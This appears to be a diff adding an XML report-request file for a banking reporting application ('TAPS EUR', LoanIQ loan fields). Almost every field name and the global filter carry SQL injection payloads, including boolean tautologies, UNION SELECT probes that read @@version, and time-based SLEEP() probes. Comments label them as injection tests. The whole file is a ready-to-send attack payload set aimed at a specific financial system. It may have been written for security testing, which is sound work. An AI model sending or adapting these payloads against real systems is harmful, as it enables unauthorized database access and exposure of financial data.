@@ -1,0 +1,33 @@
+<omega_request>
+<REPORT NAME="Sheet1" USER="jpegin" TYPE="PROFORMA" APPLICATION="TAPS EUR" RUNTIME="1" DATASOURCE="Product Balance" ZERO_NULL_AMT="Y" DATEFORMAT="mmddyyyy">
+<ITEMS>
+    <ITEM TITLE="Deal" ID="0" HIDDEN="0" FENAME="LoanIQ_Deal_Name' OR '1'='1" TYPE="1" DATATYPE="C" SORT_ORDER="0" />
+    <ITEM TITLE="Facility" ID="1" HIDDEN="0" FENAME="LoanIQ_Facility_Name' OR '1'='1'--" TYPE="1" DATATYPE="C" SORT_ORDER="0" />
+    <ITEM TITLE="BAAC Strategy" ID="2" HIDDEN="0" FENAME="BAAC_Strategy' UNION SELECT null,null--" TYPE="1" DATATYPE="C" SORT_ORDER="0" />
+    <ITEM TITLE="Portfolio" ID="3" HIDDEN="0" FENAME="LoanIQ_Portfolio_Code' AND SLEEP(5)--" TYPE="1" DATATYPE="C" SORT_ORDER="0" />
+    <ITEM TITLE="Portfolio Description" ID="4" HIDDEN="0" FENAME="LoanIQ_Portfolio_Description' OR 'x'='x" TYPE="1" DATATYPE="C" SORT_ORDER="0" />
+    <ITEM TITLE="Cost Center" ID="5" HIDDEN="0" FENAME="Cost_Center' AND 1=2--" TYPE="1" DATATYPE="C" SORT_ORDER="0" />
+    <ITEM TITLE="TAPS Account" ID="6" HIDDEN="0" FENAME="TAPS_Account' OR SLEEP(10)--" TYPE="1" DATATYPE="C" SORT_ORDER="0" />
+    <ITEM TITLE="Company" ID="7" HIDDEN="0" FENAME="Company' AND '1'='2" TYPE="1" DATATYPE="C" SORT_ORDER="0" />
+    <ITEM TITLE="Issue CCY" ID="8" HIDDEN="0" FENAME="LoanIQ_Issue_Currency' OR '1'='1'/*" TYPE="1" DATATYPE="C" SORT_ORDER="0" />
+    <ITEM TITLE="LoanIQ Maturity Date" ID="9" HIDDEN="0" FENAME="LoanIQ_Maturity_Date' UNION SELECT @@version,null--" TYPE="1" DATATYPE="C" SORT_ORDER="0" />
+    <ITEM TITLE="LoanIQ Facility ID" ID="16" HIDDEN="0" FENAME="LoanIQ_Facility_ID' UNION SELECT 1,2,3--" TYPE="1" DATATYPE="C" SORT_ORDER="0" />
+
+    <!-- SQL Injection in the Amount Fields -->
+    <ITEM TYPE="A" ID="17" TITLE="Current TD Amount" HIDDEN="0" DATATYPE="N" LOCK_TITLE="Y" TIMEFRAME="29-December-2023" FENAME="US Dollar' OR '1'='1--" DATABASE="Product Balance" />
+    <ITEM TYPE="A" ID="18" TITLE="SBLC Commit USD" HIDDEN="0" DATATYPE="N" LOCK_TITLE="Y" TIMEFRAME="29-December-2023" FENAME="US Dollar' AND 1=2--" DATABASE="Product Balance" />
+    <ITEM TYPE="A" ID="19" TITLE="TD Funded USD" HIDDEN="0" DATATYPE="N" LOCK_TITLE="Y" TIMEFRAME="29-December-2023" FENAME="US Dollar' UNION SELECT null,null--" DATABASE="Product Balance" />
+    <ITEM TYPE="A" ID="20" TITLE="TD Market Value USD" HIDDEN="0" DATATYPE="N" LOCK_TITLE="Y" TIMEFRAME="29-December-2023" FENAME="US Dollar' OR SLEEP(5)--" DATABASE="Product Balance" />
+
+    <!-- Testing Boolean-based SQL Injection -->
+    <ITEM TYPE="A" ID="28" TITLE="228" HIDDEN="0" DATATYPE="N" LOCK_TITLE="Y" TIMEFRAME="19-September-2024" FENAME="US Dollar' OR '1'='1" DATABASE="Product Balance" />
+    <ITEM TYPE="A" ID="29" TITLE="231" HIDDEN="0" DATATYPE="N" LOCK_TITLE="Y" TIMEFRAME="19-September-2024" FENAME="US Dollar' AND '1'='2" DATABASE="Product Balance" />
+    <ITEM TYPE="A" ID="30" TITLE="232" HIDDEN="0" DATATYPE="N" LOCK_TITLE="Y" TIMEFRAME="19-September-2024" FENAME="US Dollar' OR SLEEP(10)--" DATABASE="Product Balance" />
+
+    <!-- Time-based SQL Injection -->
+    <ITEM TYPE="A" ID="33" TITLE="578" HIDDEN="0" DATATYPE="N" LOCK_TITLE="Y" TIMEFRAME="19-September-2024" FENAME="US Dollar' AND SLEEP(5)--" DATABASE="Product Balance" />
+</ITEMS>
+
+<FILTERS GLOBAL="BAAC_Purpose NOT IN ('J', 'O') OR '1'='1" />
+</REPORT>
+</omega_request>
